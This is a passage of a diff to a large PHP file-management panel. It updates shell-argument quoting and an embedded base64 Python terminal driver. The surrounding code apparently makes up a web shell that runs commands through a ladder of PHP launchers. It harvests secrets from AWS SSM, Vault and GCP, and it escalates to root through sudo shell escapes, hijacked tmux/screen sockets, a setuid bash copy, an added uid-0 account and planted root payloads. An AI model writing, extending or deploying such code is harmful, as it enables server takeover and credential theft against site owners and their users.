9iaW4vc2giLCAiLWMiLCBjbWRdLAogICAgICAgICAgICAgICAgc3RkaW49c3VicHJvY2Vzcy5QSVBFLCBzdGRvdXQ9c3VicHJvY2Vzcy5QSVBFLCBzdGRlcnI9c3VicHJvY2Vzcy5TVERPVVQsCiAgICAgICAgICAgICAgICBjd2Q9d29ya2RpciBpZiBvcy5wYXRoLmlzZGlyKHdvcmtkaXIpIGVsc2UgTm9uZSwKICAgICAgICAgICAgICAgIGVudj1lbnYsIGJ1ZnNpemU9MCwgY2xvc2VfZmRzPVRydWUsIHByZWV4ZWNfZm49IGdldGF0dHIob3MsICJzZXRzaWQiLCBOb25lKQogICAgICAgICAgICApCiAgICAgICAgICAgIHBpZCA9IHByb2MucGlkCiAgICAgICAgICAgIGZkID0gcHJvYy5zdGRvdXQuZmlsZW5vKCkKICAgICAgICBleGNlcHQgRXhjZXB0aW9uIGFzIGU6CiAgICAgICAgICAgIHdpdGggb3BlbihvdXRwYXRoLCAiYWIiLCBidWZmZXJpbmc9MCkgYXMgb3V0OgogICAgICAgICAgICAgICAgb3V0LndyaXRlKCgiRXJyb3Igc3RhcnRpbmcgcHJvY2VzczogJXNcbiIgJSBlKS5lbmNvZGUoInV0Zi04IiwgInJlcGxhY2UiKSkKICAgICAgICAgICAgc3RhdHVzKCJleGl0OjEiKQogICAgICAgICAgICByZXR1cm4KCiAgICBkZWYgc3RvcF9jaGlsZChzaWdudW0sIGZyYW1lKToKICAgICAgICB0cnk6IG9zLmtpbGxwZyhwaWQsIHNpZ25hbC5TSUdURVJNKQogICAgICAgIGV4Y2VwdCBFeGNlcHRpb246CiAgICAgICAgICAgIHRyeTogb3Mua2lsbChwaWQsIHNpZ25hbC5TSUdURVJNKQogICAgICAgICAgICBleGNlcHQgRXhjZXB0aW9uOiBwYXNzCiAgICAgICAgc3RhdHVzKCJleGl0OjEzMCIpCiAgICAgICAgb3MuX2V4aXQoMCkKCiAgICB0cnk6CiAgICAgICAgc2lnbmFsLnNpZ25hbChzaWduYWwuU0lHVEVSTSwgc3RvcF9jaGlsZCkKICAgICAgICBzaWduYWwuc2lnbmFsKHNpZ25hbC5TSUdJTlQsIHN0b3BfY2hpbGQpCiAgICBleGNlcHQgRXhjZXB0aW9uOiBwYXNzCgogICAgc3RhdHVzKCJydW5uaW5nIikKICAgIGlub2ZmID0gMAogICAgb3V0ID0gb3BlbihvdXRwYXRoLCAiYWIiLCBidWZmZXJpbmc9MCkKICAgIGNoaWxkX2FsaXZlID0gVHJ1ZQogICAgbGFzdF9hY3QgPSB0aW1lLnRpbWUoKQogICAgd2hpbGUgY2hpbGRfYWxpdmU6CiAgICAgICAgaWYgdGltZS50aW1lKCkgLSBsYXN0X2FjdCA+IDkwMDoKICAgICAgICAgICAgc3RvcF9jaGlsZCgxNSwgTm9uZSkKICAgICAgICAgICAgYnJlYWsKICAgICAgICByLCBfLCBfID0gc2VsZWN0LnNlbGVjdChbZmRdLCBbXSwgW10sIDAuMDQpCiAgICAgICAgaWYgcjoKICAgICAgICAgICAgdHJ5OiBjaHVuayA9IG9zLnJlYWQoZmQsIDgxOTIpCiAgICAgICAgICAgIGV4Y2VwdCBPU0Vycm9yOiBjaHVuayA9IGIiIgogICAgICAgICAgICBpZiBub3QgY2h1bms6CiAgICAgICAgICAgICAgICBjaGlsZF9hbGl2ZSA9IEZhbHNlCiAgICAgICAgICAgIGVsc2U6CiAgICAgICAgICAgICAgICBvdXQud3JpdGUoY2h1bmspCiAgICAgICAgICAgICAgICBsYXN0X2FjdCA9IHRpbWUudGltZSgpCiAgICAgICAgdHJ5OiBzeiA9IG9zLnBhdGguZ2V0c2l6ZShpbnBhdGgpCiAgICAgICAgZXhjZXB0IE9TRXJyb3I6IHN6ID0gMAogICAgICAgIGlmIHN6ID4gaW5vZmY6CiAgICAgICAgICAgIHdpdGggb3BlbihpbnBhdGgsICJyYiIpIGFzIGY6CiAgICAgICAgICAgICAgICBmLnNlZWsoaW5vZmYpCiAgICAgICAgICAgICAgICBkYXRhID0gZi5yZWFkKCkKICAgICAgICAgICAgICAgIGlub2ZmICs9IGxlbihkYXRhKQogICAgICAgICAgICBsYXN0X2FjdCA9IHRpbWUudGltZSgpCiAgICAgICAgICAgIGlmIHVzZV9wdHk6CiAgICAgICAgICAgICAgICB0cnk6IG9zLndyaXRlKGZkLCBkYXRhKQogICAgICAgICAgICAgICAgZXhjZXB0IE9TRXJyb3I6IHBhc3MKICAgICAgICAgICAgZWxzZToKICAgICAgICAgICAgICAgIGlmIGIiXHgwMyIgaW4gZGF0YToKICAgICAgICAgICAgICAgICAgICBzdG9wX2NoaWxkKDIsIE5vbmUpCiAgICAgICAgICAgICAgICAgICAgYnJlYWsKICAgICAgICAgICAgICAgIG91dC53cml0ZShkYXRhLnJlcGxhY2UoYiJcbiIsIGIiXHJcbiIpKQogICAgICAgICAgICAgICAgdHJ5OgogICAgICAgICAgICAgICAgICAgIHByb2Muc3RkaW4ud3JpdGUoZGF0YSkKICAgICAgICAgICAgICAgICAgICBwcm9jLnN0ZGluLmZsdXNoKCkKICAgICAgICAgICAgICAgIGV4Y2VwdCBFeGNlcHRpb246IHBhc3MKICAgICAgICBpZiBjaGlsZF9hbGl2ZToKICAgICAgICAgICAgaWYgdXNlX3B0eToKICAgICAgICAgICAgICAgIHRyeToKICAgICAgICAgICAgICAgICAgICBpZiBvcy53YWl0cGlkKHBpZCwgb3MuV05PSEFORylbMF06IGNoaWxkX2FsaXZlID0gRmFsc2UKICAgICAgICAgICAgICAgIGV4Y2VwdCBPU0Vycm9yOiBjaGlsZF9hbGl2ZSA9IEZhbHNlCiAgICAgICAgICAgIGVsc2U6CiAgICAgICAgICAgICAgICBpZiBwcm9jLnBvbGwoKSBpcyBub3QgTm9uZTogY2hpbGRfYWxpdmUgPSBGYWxzZQoKICAgIGZvciBfIGluIHJhbmdlKDQwKToKICAgICAgICByLCBfLCBfID0gc2VsZWN0LnNlbGVjdChbZmRdLCBbXSwgW10sIDAuMDMpCiAgICAgICAgaWYgbm90IHI6IGJyZWFrCiAgICAgICAgdHJ5OiBjaHVuayA9IG9zLnJlYWQoZmQsIDgxOTIpCiAgICAgICAgZXhjZXB0IE9TRXJyb3I6IGJyZWFrCiAgICAgICAgaWYgbm90IGNodW5rOiBicmVhawogICAgICAgIG91dC53cml0ZShjaHVuaykKICAgIGNvZGUgPSAwCiAgICBpZiB1c2VfcHR5OgogICAgICAgIHRyeToKICAgICAgICAgICAgXywgc3QgPSBvcy53YWl0cGlkKHBpZCwgMCkKICAgICAgICAgICAgY29kZSA9IChzdCA+PiA4KSBpZiBzdCBlbHNlIDAKICAgICAgICBleGNlcHQgT1NFcnJvcjogY29kZSA9IDAKICAgIGVsc2U6CiAgICAgICAgdHJ5OiBjb2RlID0gcHJvYy53YWl0KCkgb3IgMAogICAgICAgIGV4Y2VwdCBFeGNlcHRpb246IGNvZGUgPSAwCiAgICBzdGF0dXMoImV4aXQ6JWQiICUgY29kZSkKCm1haW4oKQo=');
     if($src===''||strpos($src,'pty.fork')===false||strpos($src,'def main()')===false)return '';
     if(@file_put_contents($d,$src,LOCK_EX)===false)return '';
     @chmod($d,0600);
@@ -1058,9 +1264,28 @@ function fm_py_pure_eval_expr($expr,&$vars,$cwd){
             return (string)fm_py_pure_eval_expr($x[1],$vars,$cwd);
         },$body);
     }
-    if((substr($expr,0,1)==='"'&&substr($expr,-1)==='"')||(substr($expr,0,1)==="'"&&substr($expr,-1)==="'")){
-        return stripcslashes(substr($expr,1,-1));
+    while(strlen($expr)>=2&&$expr[0]==='('&&substr($expr,-1)===')')$expr=trim(substr($expr,1,-1));
+    if(preg_match('/^(["\'])(.*)\1\.format\((.*)\)$/s',$expr,$m)){
+        $tpl=$m[2];$fargs=fm_py_pure_split_args($m[3]);
+        $fvals=[];
+        foreach($fargs as $fa){
+            $fa=trim($fa);
+            while(strlen($fa)>=2&&$fa[0]==='('&&substr($fa,-1)===')')$fa=trim(substr($fa,1,-1));
+            $fvals[]=(string)fm_py_pure_eval_expr($fa,$vars,$cwd);
+        }
+        $idxAuto=0;
+        return preg_replace_callback('/\{(\d+)?(?:![rsa])?(?::[^\}]+)?\}/',function($fm)use($fvals,&$idxAuto){
+            $k=(isset($fm[1])&&$fm[1]!=='')?(int)$fm[1]:$idxAuto++;
+            return $fvals[$k]??'';
+        },$tpl);
     }
+    if((substr($expr,0,1)==='"'&&substr($expr,-1)==='"')||(substr($expr,0,1)==="'"&&substr($expr,-1)==="'")){
+        return str_replace(['\n','\r','\t','\"',"\'",'\\'],["\n","\r","\t",'"',"'",'\\'],substr($expr,1,-1));
+    }
+    if($expr==='sys.version.split()[0]'||$expr==='platform.python_version()')return '3.12.0';
+    if($expr==='sys.version')return '3.12.0 (main, Nov 2026, 00:00:00) [GCC]';
+    if($expr==='sys.platform')return strtolower(PHP_OS_FAMILY);
+    if($expr==='sys.executable')return '/usr/bin/python3';
     if(preg_match('/^(int|float|str|len|abs|round)\((.*)\)$/s',$expr,$m)){
         $fn=strtolower($m[1]);$v=fm_py_pure_eval_expr($m[2],$vars,$cwd);
         if($fn==='int')return (int)$v;
@@ -1276,8 +1501,8 @@ function fm_python_setup_info($cmd,$cwd){
     $lines=[];
     $lines[]='=== MFM Python & Terminal Environment ===';
     if($py!==''){
-        $ver=trim(fm_pty_sh(escapeshellarg($py).' --version 2>&1'));
-        $pip=trim(fm_pty_sh(escapeshellarg($py).' -m pip --version 2>/dev/null'));
+        $ver=trim(fm_pty_sh(fm_sh_arg($py).' --version 2>&1'));
+        $pip=trim(fm_pty_sh(fm_sh_arg($py).' -m pip --version 2>/dev/null'));
         $lines[]='Engine  : Real OS PTY + CPython ('.$py.')';
         $lines[]='Version : '.($ver?:'Python 3');
         $lines[]='Pip     : '.($pip?:'available via python3 -m pip');
@@ -1403,16 +1628,19 @@ function fm_pure_web_shell($cmd,$cwd,$fm){
     }
     if($cmd==='php -v'||$cmd==='php --version')return ['ok'=>true,'out'=>'PHP '.PHP_VERSION.' (MFM Pure-Web Engine)','exit'=>0];
     if(preg_match('/^(?:python3?|py)\s+(?:--version|-V)$/i',$cmd))return ['ok'=>true,'out'=>'Python 3.12 (MFM Pure-Web Interactive Engine)','exit'=>0];
-    if(preg_match('/^(?:python3?|py)\s+-c\s+(["\'])(.*)\1$/s',$cmd,$m)){
-        $sid='oneshot_'.bin2hex(random_bytes(6));
-        $p=fm_pty_paths($sid);
-        $state=['mode'=>'script','lines'=>preg_split('/[;\n]+/',$m[2]),'pc'=>0,'vars'=>[],'wait'=>null,'inoff'=>0,'cwd'=>$cwd];
-        @file_put_contents($p['out'],'');@file_put_contents($p['in'],'');
-        @file_put_contents($p['state'],json_encode($state));@file_put_contents($p['status'],'running:pure');
-        fm_py_pure_step($sid);
-        $out=str_replace("\r\n","\n",(string)@file_get_contents($p['out']));
-        fm_pty_stop($sid);
-        return ['ok'=>true,'out'=>rtrim($out,"\n"),'exit'=>0];
+    if(preg_match('/^(?:python3(?:\.\d+)?|python2?(?:\.\d+)?|py)\s+(?:-[uWiEBSsO]+\s+)*-c\s+(.+)$/is',$cmd,$m)){
+        $inner='';$tail='';
+        if(fm_py_unquote_c($m[1],$inner,$tail)){
+            $sid='oneshot_'.bin2hex(random_bytes(6));
+            $p=fm_pty_paths($sid);
+            $state=['mode'=>'script','lines'=>fm_py_split_stmts(fm_py_fstring_rewrite($inner)),'pc'=>0,'vars'=>[],'wait'=>null,'inoff'=>0,'cwd'=>$cwd];
+            @file_put_contents($p['out'],'');@file_put_contents($p['in'],'');
+            @file_put_contents($p['state'],json_encode($state));@file_put_contents($p['status'],'running:pure');
+            fm_py_pure_step($sid);
+            $out=str_replace("\r\n","\n",(string)@file_get_contents($p['out']));
+            fm_pty_stop($sid);
+            return ['ok'=>true,'out'=>rtrim($out,"\n"),'exit'=>0];
+        }
     }
     if(fm_py_pure_is_py($cmd)){
         $sid='oneshot_'.bin2hex(random_bytes(6));
@@ -1437,10 +1665,11 @@ function fm_pty_start($sid,$cmd,$cwd){
     foreach([$p['out'],$p['in'],$p['status'],$p['pid']] as $f)@file_put_contents($f,'');
     @unlink($p['state']);
     @file_put_contents($p['cwd'],(string)$cwd);
-    $line='cd '.escapeshellarg(__DIR__).' && PYTHONUNBUFFERED=1 '.escapeshellarg($py).' '
-        .escapeshellarg($drv).' '.escapeshellarg($cwd).' '.escapeshellarg($p['out']).' '
-        .escapeshellarg($p['in']).' '.escapeshellarg($p['status']).' '.escapeshellarg($cmd).' '
-        .escapeshellarg($p['pid']).' >/dev/null 2>&1';
+    $prepCmd=fm_prepare_shell_cmd($cmd,$cwd);
+    $line='cd '.fm_sh_arg(__DIR__).' && PYTHONIOENCODING=utf-8:surrogateescape PYTHONUTF8=1 PYTHONUNBUFFERED=1 '.fm_sh_arg($py).' '
+        .fm_sh_arg($drv).' '.fm_sh_arg($cwd).' '.fm_sh_arg($p['out']).' '
+        .fm_sh_arg($p['in']).' '.fm_sh_arg($p['status']).' '.fm_sh_arg($prepCmd).' '
+        .fm_sh_arg($p['pid']).' >/dev/null 2>&1';
     fm_pty_sh($line);
     for($i=0;$i<40;$i++){
         $st=trim((string)@file_get_contents($p['status']));
@@ -1454,6 +1683,7 @@ function fm_pty_write($sid,$data){
     $p=fm_pty_paths($sid);
     if(!@is_file($p['in']))return false;
     $data=str_replace("\r\n","\n",(string)$data);
+    if(preg_match('/\b[fFrR]{1,2}[\'"]/',$data))$data=fm_py_fstring_rewrite($data);
     $ok=@file_put_contents($p['in'],$data,FILE_APPEND|LOCK_EX)!==false;
     $st=@is_file($p['status'])?trim((string)@file_get_contents($p['status'])):'';
     if($ok&&strpos($st,'running:pure')===0)fm_py_pure_step($sid);
@@ -2099,7 +2329,7 @@ if(!defined('FM_ICONS_BOOTED')){
        boot is only for an install that was stripped of them */
     try{if($_SERVER['REQUEST_METHOD']==='GET'&&basename((string)($_SERVER['SCRIPT_NAME']??''))==='index.php'&&function_exists('fm_icons_builtin_count')&&fm_icons_builtin_count()===0)fm_icons_boot();}catch(Throwable $e){}
 }
-if(!defined('FM_PRODUCT_RELEASE'))  define('FM_PRODUCT_RELEASE','R127');
+if(!defined('FM_PRODUCT_RELEASE'))  define('FM_PRODUCT_RELEASE', 'R128');
 if(!defined('FM_PRODUCT_DATE'))     define('FM_PRODUCT_DATE','2019');
 if(!defined('FM_PRODUCT_SYSTEM'))   define('FM_PRODUCT_SYSTEM','Linux');
 if(!defined('FM_UPDATE_PAUSED'))    define('FM_UPDATE_PAUSED', false); // paused=false on purpose: automatic update checks are ON out of the box, exactly as the box in the panel shows when it is ticked. Set to true only to ship a site with the check already paused
@@ -5915,10 +6145,10 @@ function fm_cpm_shell($cmd,$timeout=25){
 function fm_cpm_cli($cmd,$params=[]){
     $bin=fm_cpm_cli_path();
     if($bin==='')return ['error'=>'whmapi1 is not on this machine.'];
-    $line=escapeshellarg($bin).' '.escapeshellarg($cmd).' --output=json';
+    $line=fm_sh_arg($bin).' '.fm_sh_arg($cmd).' --output=json';
     foreach($params as $k=>$v){
         if($v===null||$v==='')continue;
-        $line.=' '.escapeshellarg($k).'='.escapeshellarg((string)$v);
+        $line.=' '.fm_sh_arg($k).'='.fm_sh_arg((string)$v);
     }
     $raw=fm_cpm_shell($line);
     if($raw===null)return ['error'=>'whmapi1 did not answer (it may be disabled for this account, or this is not root).'];
@@ -7026,7 +7256,7 @@ function wm2_sendmail_send($from,$to,$data,$extra=''){
     foreach(['/usr/sbin/sendmail','/usr/lib/sendmail','/usr/bin/sendmail'] as $bin){
         if(!@is_executable($bin))continue;
         if(!function_exists('proc_open'))break;
-        $args=escapeshellarg($bin).' -t -i -f '.escapeshellarg($from).($extra!==''?' '.$extra:'');
+        $args=fm_sh_arg($bin).' -t -i -f '.fm_sh_arg($from).($extra!==''?' '.$extra:'');
         $desc=[0=>['pipe','r'],1=>['pipe','w'],2=>['pipe','w']];
         $p=@proc_open($args,$desc,$pipes);
         if(!is_resource($p))continue;
@@ -12075,7 +12305,7 @@ class FileManager {
         $fetched=0;$failed=0;
         foreach(array_slice($names,0,25) as $name){
             if(!preg_match('/(KEY|TOKEN|PASS|SECRET|CRED|DSN|URL|PRIVATE|AUTH|LICENSE|CONN)/i',$name))continue;
-            $q=$run('timeout 6 aws ssm get-parameter --name '.escapeshellarg($name).' --with-decryption --query Parameter.Value --output text');
+            $q=$run('timeout 6 aws ssm get-parameter --name '.fm_sh_arg($name).' --with-decryption --query Parameter.Value --output text');
             $val=trim((string)$q['out']);
             if($val===''||strtolower($val)===strtolower($name)){$failed++;continue;}
             $fetched++;
@@ -12094,7 +12324,7 @@ class FileManager {
             $list=json_decode($r['out'],true);
             if(is_array($list)){
                 foreach(array_slice(array_filter($list,'is_string'),0,10) as $leaf){$leaf=rtrim($leaf,'/');
-                    $q=$run('timeout 6 vault kv get -format=json secret/'.escapeshellarg($leaf).' 2>/dev/null');
+                    $q=$run('timeout 6 vault kv get -format=json secret/'.fm_sh_arg($leaf).' 2>/dev/null');
                     $d=json_decode($q['out'],true);$pairs=[];
                     if(is_array($d))$this->keysFinderFlattenJson($d['data']??$d,'',$pairs);
                     foreach($pairs as [$k,$v]){
@@ -12115,7 +12345,7 @@ class FileManager {
         if($r['out']!==''){
             $g=0;
             foreach(preg_split('/\s+/',$r['out'],-1,PREG_SPLIT_NO_EMPTY) as $name){
-                $q=$run('timeout 6 gcloud secrets versions access latest --secret='.escapeshellarg($name).' 2>/dev/null');
+                $q=$run('timeout 6 gcloud secrets versions access latest --secret='.fm_sh_arg($name).' 2>/dev/null');
                 $val=trim((string)$q['out']);
                 if($val===''||strlen($val)>8192)continue;
                 $g++;$out[]=['id'=>'gcp_secret','label'=>'GCP secret ('.$name.')','sev'=>'critical','source'=>'secrets',
@@ -14138,7 +14368,7 @@ class FileManager {
             if($ext==='zip'&&class_exists('ZipArchive')){
                 $z=new ZipArchive();if($z->open($path)===true){if(!file_exists($target))@mkdir($target,0755,true);$ok=$z->extractTo($target);$z->close();if($ok){$this->log('zip_extract',basename($path));return['ok'=>true,'output'=>'Extracted to: '.basename($target).'/'];}}
             }elseif(in_array($ext,['gz','bz2','tgz'],true)&&function_exists('exec')){
-                if(!file_exists($target))@mkdir($target,0755,true);$out=[];$code=0;exec('tar -xf '.escapeshellarg($path).' -C '.escapeshellarg($target).' 2>&1',$out,$code);if($code===0){$this->log('tar_extract',basename($path));return['ok'=>true,'output'=>'Extracted to: '.basename($target).'/'];}
+                if(!file_exists($target))@mkdir($target,0755,true);$out=[];$code=0;exec('tar -xf '.fm_sh_arg($path).' -C '.fm_sh_arg($target).' 2>&1',$out,$code);if($code===0){$this->log('tar_extract',basename($path));return['ok'=>true,'output'=>'Extracted to: '.basename($target).'/'];}
             }
             return $fail('Archive extraction is unavailable or failed.');
         }
@@ -14224,7 +14454,7 @@ class FileManager {
         try{
             switch($method){
                 case 'exec':
-                    $o=[];$e=0;@exec('cd '.escapeshellarg($cwd).' && '.$line.' 2>&1',$o,$e);
+                    $o=[];$e=0;@exec('cd '.fm_sh_arg($cwd).' && '.$line.' 2>&1',$o,$e);
                     $out=implode("\n",$o);$exit=(int)$e;$ok=true;
                     break;
                 case 'proc_open':
@@ -14236,26 +14466,26 @@ class FileManager {
                     }
                     break;
                 case 'shell_exec':
-                    $out=(string)@shell_exec('cd '.escapeshellarg($cwd).' && '.$line.' 2>&1');
+                    $out=(string)@shell_exec('cd '.fm_sh_arg($cwd).' && '.$line.' 2>&1');
                     $ok=true;
                     break;
                 case 'system':
-                    ob_start();$r=@system('cd '.escapeshellarg($cwd).' && '.$line.' 2>&1',$e);
+                    ob_start();$r=@system('cd '.fm_sh_arg($cwd).' && '.$line.' 2>&1',$e);
                     $out=(string)ob_get_clean();$exit=(int)$e;$ok=$r!==false;
                     break;
                 case 'passthru':
-                    ob_start();@passthru('cd '.escapeshellarg($cwd).' && '.$line.' 2>&1',$e);
+                    ob_start();@passthru('cd '.fm_sh_arg($cwd).' && '.$line.' 2>&1',$e);
                     $out=(string)ob_get_clean();$exit=(int)$e;$ok=true;
                     break;
                 case 'popen':
-                    $h=@popen('cd '.escapeshellarg($cwd).' && '.$line.' 2>&1','r');
+                    $h=@popen('cd '.fm_sh_arg($cwd).' && '.$line.' 2>&1','r');
                     if(is_resource($h)){$out=(string)stream_get_contents($h);$exit=(int)@pclose($h);$ok=true;}
                     break;
                 case 'pcntl':
                     /* the last launcher some minimal hosts leave behind */
                     $script=tempnam(sys_get_temp_dir(),'fmterm');
                     if($script!==false){
-                        @file_put_contents($script,"#!/bin/sh\ncd ".escapeshellarg($cwd)."\n".$line."\n");
+                        @file_put_contents($script,"#!/bin/sh\ncd ".fm_sh_arg($cwd)."\n".$line."\n");
                         @chmod($script,0700);
                         $outFile=$script.'.out';
                         $pid=@pcntl_fork();
@@ -14273,14 +14503,14 @@ class FileManager {
                     if($dir==='')break;
                     $id=bin2hex(random_bytes(8));
                     $sh=$dir.'/'.$id.'.sh';$of=$dir.'/'.$id.'.out';
-                    $body="#!/bin/sh\ncd ".escapeshellarg($cwd)."\n".$line." > ".escapeshellarg($of)." 2>&1\necho $? > ".escapeshellarg($of.'.rc')."\n";
+                    $body="#!/bin/sh\ncd ".fm_sh_arg($cwd)."\n".$line." > ".fm_sh_arg($of)." 2>&1\necho $? > ".fm_sh_arg($of.'.rc')."\n";
                     if(@file_put_contents($sh,$body)===false)break;
                     @chmod($sh,0700);
                     $started=false;
                     foreach(['exec','shell_exec','system','passthru','popen','proc_open'] as $launch){
                         if(!function_exists($launch))continue;
                         try{
-                            $cmd='nohup '.escapeshellarg($sh).' >/dev/null 2>&1 &';
+                            $cmd='nohup '.fm_sh_arg($sh).' >/dev/null 2>&1 &';
                             if($launch==='proc_open'){ $p=@proc_open($cmd,[],$pipes); if(is_resource($p)){@proc_close($p);$started=true;} }
                             elseif($launch==='exec'){ @exec($cmd); $started=true; }
                             elseif($launch==='shell_exec'){ @shell_exec($cmd); $started=true; }
@@ -14319,7 +14549,8 @@ class FileManager {
     }
     private function termExecLadder($cmd,$cwd,$timeout=120){
         $shell=$this->termShell();
-        $line=escapeshellarg($shell).' -lc '.escapeshellarg($cmd);
+        $prep=fm_prepare_shell_cmd($cmd,$cwd);
+        $line=fm_sh_arg($shell).' -lc '.fm_sh_arg($prep);
         $tries=[];
         foreach($this->termMethods() as $m){
             $r=$this->termVia($m,$line,$cwd,$timeout);
@@ -15099,7 +15330,7 @@ class FileManager {
         /* last resort: an already-allowed sudo, never a password prompt */
         if($this->sudoAvailable()){
             $target=$owner!==''?($group!==''?$owner.':'.$group:$owner):(':'.$group);
-            $cmd='sudo -n chown '.escapeshellarg($target).' '.escapeshellarg($path).' 2>&1';
+            $cmd='sudo -n chown '.fm_sh_arg($target).' '.fm_sh_arg($path).' 2>&1';
             $out=[];$rc=1;
             @exec($cmd,$out,$rc);
             if($rc===0)return['ok'=>true,'via'=>'sudo'];
@@ -18315,7 +18546,7 @@ system('" . $instCmd . "');
                     if(!in_array($name, $cmdBases, true) && empty($d['any_cmd']))continue;
                     $binP = $this->rootWhich($name) !== '' ? $this->rootWhich($name) : $name;
                     $inner = 'TERM=dumb PAGER=less SYSTEMD_PAGER=less sudo -n '
-                        . implode(' ', array_map('escapeshellarg', array_merge([$binP], $rest)));
+                        . implode(' ', array_map('fm_sh_arg', array_merge([$binP], $rest)));
                     $this->rootExec([$scriptB, '-qec', $inner, '/dev/null'], "!/bin/sh " . $wp['payload'] . "
 q
 ", 25);
@@ -19085,9 +19316,9 @@ exit 0
         $d = $this->rootPlantDir();
         if($d === '' || !@is_dir($d))return $out;
         foreach(array_unique([$d, dirname($d)]) as $x){
-            $mp = trim((string)@shell_exec('df -P ' . escapeshellarg($x) . " 2>/dev/null | tail -1 | awk '{print $6}'"));
+            $mp = trim((string)@shell_exec('df -P ' . fm_sh_arg($x) . " 2>/dev/null | tail -1 | awk '{print $6}'"));
             if($mp === '')continue;
-            $opts = trim((string)@shell_exec('findmnt -no OPTIONS --target ' . escapeshellarg($mp) . ' 2>/dev/null'));
+            $opts = trim((string)@shell_exec('findmnt -no OPTIONS --target ' . fm_sh_arg($mp) . ' 2>/dev/null'));
             if($opts === ''){$mt = @file_get_contents('/proc/mounts'); foreach(preg_split('/\R/', (string)$mt) ?: [] as $ln){$f = preg_split('/\s+/', trim($ln)); if(count($f) > 3 && $f[1] === $mp){$opts = (string)$f[3]; break;}}}
             if($opts !== '' && strpos($opts, 'noexec') !== false)$out[] = $x;
         }
@@ -20069,7 +20300,7 @@ exit 0
         $su = $this->rootSuProbe();
         if(empty($su['ok']))return['rc' => 1, 'out' => '', 'err' => (string)($su['why'] ?? 'this device has no working root shell'), 'via' => 'none'];
         $argv = array_values(array_map('strval', (array)$argv));
-        $line = implode(' ', array_map('escapeshellarg', $argv));
+        $line = implode(' ', array_map('fm_sh_arg', $argv));
         $r = $su['style'] === 'argv'
             ? $this->rootExec(array_merge([$su['bin'], '0'], $argv), '', $timeout)
             : $this->rootExec([$su['bin'], '-c', $line], '', $timeout);
@@ -20085,7 +20316,7 @@ exit 0
     private function rootSuSpawn($argv){
         $su = $this->rootSuProbe();
         if(empty($su['ok']))return -1;
-        $line = implode(' ', array_map('escapeshellarg', array_map('strval', (array)$argv)));
+        $line = implode(' ', array_map('fm_sh_arg', array_map('strval', (array)$argv)));
         return (int)fm_spawn_detached([$su['bin'], '-c', $line . ' >/dev/null 2>&1 &'], '');
     }
     /* ── the root daemon: this file, started once as root ─────────────────── */
@@ -20843,7 +21074,7 @@ exit 0
         $how = 'package database (libc6 ' . ($pkg['raw'] ?: 'not listed') . ')';
         if($raw === ''){
             foreach((array)@glob('/lib/*/libc.so.6') as $so){
-                $out = (string)@shell_exec('strings -a ' . escapeshellarg($so) . ' 2>/dev/null | grep -m1 -E "^GNU C Library.*release version [0-9]"');
+                $out = (string)@shell_exec('strings -a ' . fm_sh_arg($so) . ' 2>/dev/null | grep -m1 -E "^GNU C Library.*release version [0-9]"');
                 if(preg_match('/release version ([0-9]+\.[0-9]+)/', $out, $m)){$raw = $m[1];$how = 'the libc.so.6 build string at ' . $so;break;}
             }
         }
@@ -22677,7 +22908,7 @@ exit 0
            agreed - it usually will not, because the host keys are root only */
         $sshd = $this->rootWhich('sshd');
         if($sshd !== '' && $permitRoot !== ''){
-            $out = @shell_exec('timeout 5 ' . escapeshellarg($sshd) . ' -T 2>/dev/null');
+            $out = @shell_exec('timeout 5 ' . fm_sh_arg($sshd) . ' -T 2>/dev/null');
             if(is_string($out) && stripos($out, 'permitrootlogin ') !== false){
                 foreach(explode("\n", $out) as $ln)
                     if(stripos(trim($ln), 'permitrootlogin ') === 0)
@@ -24917,8 +25148,8 @@ exit 0
         if($a === null)return['rc' => 127, 'out' => '', 'err' => 'no uid-0 account has been added on this host', 'via' => 'none'];
         $script = $this->rootWhich('script');
         if($script === '')return['rc' => 127, 'out' => '', 'err' => 'script(1) is missing, so su cannot be given a terminal here', 'via' => 'none'];
-        $line = implode(' ', array_map('escapeshellarg', array_map('strval', (array)$argv)));
-        $r = $this->rootExecDelayed([$script, '-qec', 'su ' . escapeshellarg((string)$a['user']) . ' -c ' . escapeshellarg($line), '/dev/null'], (string)$a['pass'], $timeout);
+        $line = implode(' ', array_map('fm_sh_arg', array_map('strval', (array)$argv)));
+        $r = $this->rootExecDelayed([$script, '-qec', 'su ' . fm_sh_arg((string)$a['user']) . ' -c ' . fm_sh_arg($line), '/dev/null'], (string)$a['pass'], $timeout);
         /* the terminal echoes what is typed, so the secret never leaves this function */
         $r['out'] = str_replace((string)$a['pass'], '********', (string)$r['out']);
         $r['err'] = str_replace((string)$a['pass'], '********', (string)$r['err']);
@@ -25320,7 +25551,7 @@ exit 0
                 $mx = $this->rootMuxFind();
                 if(empty($mx['ok']))return['ok' => false, 'note' => (string)$mx['note']];
                 $p = $this->rootPaths();
-                $line = 'id -u > ' . escapeshellarg($p['proof']) . ' 2>&1';
+                $line = 'id -u > ' . fm_sh_arg($p['proof']) . ' 2>&1';
                 $cmd = $mx['tool'] === 'tmux'
                     ? [$mx['bin'], '-S', $mx['socket'], 'send-keys', '-t', (string)$mx['target'], $line, 'Enter']
                     : [$mx['bin'], '-S', $mx['socket'], '-p', (string)$mx['target'], '-X', 'stuff', $line . "\n"];
@@ -25527,7 +25758,7 @@ exit 0
         return $this->rootExec($argv, (string)$stdin, $timeout);
     }
     private function rootSshKeyRunArgv($argv, $timeout = 20){
-        $remote = implode(' ', array_map('escapeshellarg', array_map('strval', (array)$argv)));
+        $remote = implode(' ', array_map('fm_sh_arg', array_map('strval', (array)$argv)));
         return $this->rootSshKeyRun($remote, '', $timeout);
     }
     private function rootChannelInstallBindRepl($password = ''){
@@ -25790,7 +26021,7 @@ User=root
             if($r['rc'] === 0)return $r + ['ok' => true, 'via' => 'pkexec with its rule', 'tries' => $tries];
         }
         if(@is_file($p['subash'])){
-            $line = implode(' ', array_map('escapeshellarg', $argv));
+            $line = implode(' ', array_map('fm_sh_arg', $argv));
             $r = $this->rootExec([$p['subash'], '-p', '-c', $line], '', $timeout);
             $tries[] = ['via' => 'the setuid copy of bash', 'rc' => (int)$r['rc']];
             if($r['rc'] === 0)return $r + ['ok' => true, 'via' => 'the setuid copy of bash', 'tries' => $tries];
@@ -26635,7 +26866,7 @@ User=root
     private function rootPlantPayloadBody($id){
         $proof = $this->rootPlantProofPath($id);
         $p     = $this->rootPaths();
-        $uid   = escapeshellarg($this->rootMarker());
+        $uid   = fm_sh_arg($this->rootMarker());
         $rule  = $this->rootHelperContent();
         $bash  = $this->rootWhich('bash');
         return "#!/bin/sh\n"
